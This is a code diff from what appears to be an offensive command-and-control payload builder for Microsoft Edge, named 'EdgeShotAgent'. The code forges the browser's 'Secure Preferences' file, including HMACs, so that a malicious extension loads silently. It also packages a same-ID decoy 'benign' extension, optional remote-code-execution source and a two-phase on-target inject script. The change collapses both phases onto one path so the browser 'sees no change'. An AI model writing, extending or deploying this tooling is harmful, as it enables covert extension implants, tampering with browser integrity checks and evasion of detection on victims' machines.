@@ -679,28 +679,20 @@ class EdgeShotAgent(PayloadType):
             benign_bg_code = f.read()
 
         target_dir = self._resolve_target_dir(target_dir, platform)
-        malicious_name = crx_id
-        # The decoy folder on disk is named after the operator's extension
-        # (ADDONNAME, already substituted into the manifest) rather than a
-        # hardcoded "GoogleDocsOffline" string.
-        benign_name = manifest_dict.get("name") or "EdgeShot"
+        # The extension lives directly at target_dir (no sub-folder).
+        deploy_path = target_dir
 
-        deploy_path_a = _path_join(platform, target_dir, malicious_name)
-        deploy_path_b = _path_join(platform, target_dir, benign_name)
-
-        # Read the uploaded original Secure Preferences and forge both variants.
+        # Single Secure Preferences for both phases (same path, same manifest,
+        # same HMACs). Edge sees no change between Phase 1 and Phase 2.
         prefs_raw = await self._read_uploaded_file(secure_preferences_id)
         prefs_text = prefs_raw.decode("utf-8-sig")
-        prefs_a_bytes = deploy_prefs.build_secure_preferences(
-            prefs_text, crx_id, deploy_path_a, manifest_dict, device_id, browser_target,
-        )
-        prefs_b_bytes = deploy_prefs.build_secure_preferences(
-            prefs_text, crx_id, deploy_path_b, benign_dict, device_id, browser_target,
+        patched_bytes = deploy_prefs.build_secure_preferences(
+            prefs_text, crx_id, deploy_path, manifest_dict, device_id, browser_target,
         )
 
         # Render the two-phase on-target inject script.
         script_text = deploy_inject.render_gap_script(
-            cfg, target_dir, malicious_name, benign_name, platform, rce_enabled
+            cfg, target_dir, platform, rce_enabled
         )
         if not script_text:
             raise ValueError(f"No GAP template for platform '{platform}'.")
@@ -710,17 +702,13 @@ class EdgeShotAgent(PayloadType):
         zip_buffer = io.BytesIO()
         with zipfile.ZipFile(zip_buffer, "w", zipfile.ZIP_DEFLATED) as zout:
             zout.writestr("SecurePreferencesClean", prefs_raw)
-            zout.writestr("Secure Preferences A", prefs_a_bytes)
-            zout.writestr("Secure Preferences B", prefs_b_bytes)
-            # Malicious extension A (background.js + icons + optional RCE source).
+            zout.writestr("Secure Preferences A", patched_bytes)
+            zout.writestr("Secure Preferences B", patched_bytes)
             self._add_agent_files(zout, "extension_malicious", js_code, manifest_code_keyed, icons)
             if rce_enabled:
                 self._add_rce_source(zout)
-            # Benign decoy B: same ID, inert worker (re-anchors to A's cached worker).
             zout.writestr("extension_benign/manifest.json", benign_code_keyed)
             zout.writestr("extension_benign/background.js", benign_bg_code)
-            # The benign manifest is derived from the malicious one, so it also
-            # references icons/*.png; ship them so the decoy loads cleanly.
             for name, data in (icons or {}).items():
                 zout.writestr(f"extension_benign/icons/{name}", data)
             zout.writestr(script_filename, script_text)
